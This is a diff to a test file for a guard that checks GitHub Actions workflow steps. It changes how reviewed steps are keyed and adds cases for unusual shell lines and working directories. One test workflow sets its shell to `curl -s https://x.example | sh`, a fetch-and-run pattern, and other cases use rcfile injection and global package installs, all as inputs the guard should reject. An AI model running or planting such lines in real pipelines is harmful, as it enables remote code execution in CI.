@@ -7,11 +7,11 @@
 import { mkdirSync, mkdtempSync, rmSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { dirname, join } from "node:path";
-import { createHash } from "node:crypto";
-import { check, STEP_REVIEWED } from "./check-release-toolchain.mjs";
+import { check, reviewKey, STEP_REVIEWED } from "./check-release-toolchain.mjs";
 
-// (one planted step reviewed by its text's sha256; the same step edited is not)
-STEP_REVIEWED[createHash("sha256").update("for f in a b; do echo $f; done\n").digest("hex")] = "a planted reviewed step";
+// (one planted step reviewed by its key: no shell line, no working directory, its exact text; the same step edited,
+// or with another shell line, is not)
+STEP_REVIEWED[reviewKey(undefined, undefined, "for f in a b; do echo $f; done\n")] = "a planted reviewed step";
 
 const NODE = "actions/setup-node@49933ea5288caeca8642d1e84afbd3f7d6820020 # v4.4.0";
 const job = (perms, steps, extra = "") => `${perms}${extra}
@@ -50,7 +50,8 @@ const cases = [
   ["an assignment before a command fails; wrappers are heads the guard doesn't decide", wf(W, { a: job("", [run("CI=1 npx foo\nsudo npm i -g foo@1.2.3\nenv X=1 pip install foo==1.2.3\ntime npx bar@1.2.3\nnice -n 5 npx baz@1.2.3\necho foo | xargs npm install -g")]) }), ["the assignment CI=1", "sudo, a command head", "env, a command head", "time, a command head", "nice, a command head", "xargs, a command head"]],
   ["inline and delegated code the guard doesn't read", wf(W, { a: job("", [run("sh -c \"npx foo\"\nbash -s < x\nnode -e \"1\"\nnode -p \"require('./p.json')\"\nnode --require ./x.js scripts/y.mjs\npython3 -c \"print(1)\"\npython3 -m http.server\npnpm exec foo\nnpm exec foo@1.2.3")]) }), ["sh -c: inline code", "bash -s: inline code", "node -e: inline", "node -p: inline", "node --require: inline", "python -c: inline", "python -m: inline", "pnpm exec, a form", "npm exec, a form"]],
   ["outside the grammar: each fails the whole step", wf(W, { a: job("", [run("a=1; echo $a"), run("cat <<EOF\nnpm i -g foo\nEOF"), run("echo a \\\n  b"), run("echo \"unterminated"), run("v=$(npm i -g x)"), run("echo `id`"), run("(cd x && ls)"), run("if true; then echo; fi"), run("echo ${V:-x}"), run("ls &"), run("echo x |"), run("diff <(ls) x")]) }), ['";"', "a heredoc", "a backslash continuation", "an unterminated quote", 'the expansion "$(n"', "a backquote", '"("', '";"', 'the expansion "${V"', '"&"', "no command after it", "a process substitution"]],
-  ["a reviewed step by the sha256 of its text, and the same step edited", wf(W, { a: job("", [run("for f in a b; do echo $f; done"), run("for f in a b c; do echo $f; done")]) }), ["outside the guard's grammar"]],
+  ["a reviewed step by its key, and the same step edited, or with another shell line", wf(W, { a: job("", [run("for f in a b; do echo $f; done"), run("for f in a b c; do echo $f; done"), run("for f in a b; do echo $f; done", "bash -e {0}")]) }), ["outside the guard's grammar", "outside the guard's grammar"]],
+  ["shell lines other than bash, sh and GitHub's own forms, and a working-directory: only by STEP_REVIEWED", wf(W, { a: job("", [run("echo ok", "bash --noprofile --norc -eo pipefail {0}"), run("echo x", "bash --rcfile ./x.sh {0}"), "- working-directory: sub\n  run: echo x"]), b: `defaults:\n      run:\n        shell: bash -c "curl -s https://x.example | sh; bash {0}"\n    ${job("", [run("echo x")])}` }), ["the shell line \"bash --rcfile ./x.sh {0}\"", "a working-directory (sub)", "the shell line \"bash -c"]],
   ["one depth limit at every recursive entry: actions, scripts, package.json scripts", wf(W, { a: job("", ["- uses: ./.github/actions/a1", run("bash scripts/s1.sh\npnpm run loop")]) }), ["nested past the guard's depth", "nested past the guard's depth", "nested past the guard's depth"],
     { ...Object.fromEntries([1, 2, 3, 4, 5, 6, 7, 8].map((n) => [`.github/actions/a${n}/action.yml`, composite([`- uses: ./.github/actions/a${n + 1}`])])), ...Object.fromEntries([1, 2, 3, 4, 5, 6, 7, 8].map((n) => [`scripts/s${n}.sh`, `bash scripts/s${n + 1}.sh\n`])), "package.json": JSON.stringify({ scripts: { loop: "pnpm run loop" } }) }],
   ["quoted text isn't a command", wf(W, { a: job("", [run("echo \"npm install -g foo && npx bar\"\necho 'eval $(x)'")]) }), []],
